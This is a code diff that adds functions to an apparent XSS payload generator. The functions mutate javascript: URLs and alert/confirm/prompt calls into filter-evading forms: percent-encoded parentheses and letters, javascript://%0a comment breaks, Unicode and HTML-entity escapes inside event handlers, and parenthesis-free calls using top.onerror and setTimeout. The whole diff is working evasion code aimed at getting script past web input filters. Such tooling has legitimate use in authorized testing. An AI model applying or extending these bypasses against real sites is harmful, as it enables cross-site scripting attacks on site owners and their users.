@@ -113,6 +113,68 @@ def _group_call(s):
     return _CALL_RE.sub(lambda m: "(" + m.group(1) + ")(", s)
 
 
+_SCHEME_HEAD = re.compile(r"^javascript:", re.IGNORECASE)
+_IDENT_CALL = re.compile(r"\b(alert|confirm|prompt)(?=\s*[(`])")
+
+
+def _scheme_bypass(s):
+    if "<" in s or not _SCHEME_HEAD.match(s):
+        return []
+    body = s[len("javascript:"):]
+    if not body or "%" in body:
+        return []
+    out = []
+    if "(" in body or ")" in body:
+        out.append("javascript:" + body.replace("(", "%28").replace(")", "%29"))
+    m = _IDENT_CALL.search(body)
+    if m:
+        name = m.group(1)
+        enc = "%%%02x" % ord(name[0]) + name[1:]
+        hidden = body[:m.start()] + enc + body[m.end():]
+        out.append("javascript:" + hidden.replace("(", "%28").replace(")", "%29"))
+        out.append("javascript://%0a" + body)
+        out.append("javascript://%0a" + _backtick_call(body))
+    return out
+
+
+def _unicode_ident(s):
+    if "<script" in s.lower() and "</script" not in s.lower():
+        return None
+    m = _IDENT_CALL.search(s)
+    if not m:
+        return None
+    name = m.group(1)
+    return s[:m.start()] + "\\u%04x" % ord(name[0]) + name[1:] + s[m.end():]
+
+
+_HANDLER_ATTR = re.compile(r"\bon[a-z]+\s*=", re.IGNORECASE)
+
+
+def _entity_ident(s):
+    if not _HANDLER_ATTR.search(s):
+        return None
+    hm = _HANDLER_ATTR.search(s)
+    m = _IDENT_CALL.search(s, hm.end())
+    if not m:
+        return None
+    name = m.group(1)
+    return s[:m.start()] + "&#%d;" % ord(name[0]) + name[1:] + s[m.end():]
+
+
+_STMT_CALL = re.compile(r"(?:^|(?<=[=;:>]))(alert|confirm|prompt)\(1\)")
+_ANY_CALL = re.compile(r"\b(alert|confirm|prompt)\(1\)")
+
+
+def _paren_free(s):
+    out = []
+    if _STMT_CALL.search(s):
+        out.append(_STMT_CALL.sub(lambda m: "top.onerror=%s;throw+1" % m.group(1), s, count=1))
+    if _ANY_CALL.search(s):
+        out.append(_ANY_CALL.sub(
+            lambda m: "setTimeout`%s\\x281\\x29`" % m.group(1), s, count=1))
+    return out
+
+
 def variants(payload, char_map=None):
     out = []
     seen = set()
@@ -138,6 +200,12 @@ def variants(payload, char_map=None):
         add(v)
     add(_group_call(payload))
     add(_fullwidth_brackets(payload))
+    for v in _scheme_bypass(payload):
+        add(v)
+    add(_unicode_ident(payload))
+    add(_entity_ident(payload))
+    for v in _paren_free(payload):
+        add(v)
 
     blocked_paren = char_map is not None and not char_map.get("(", True)
     if blocked_paren:
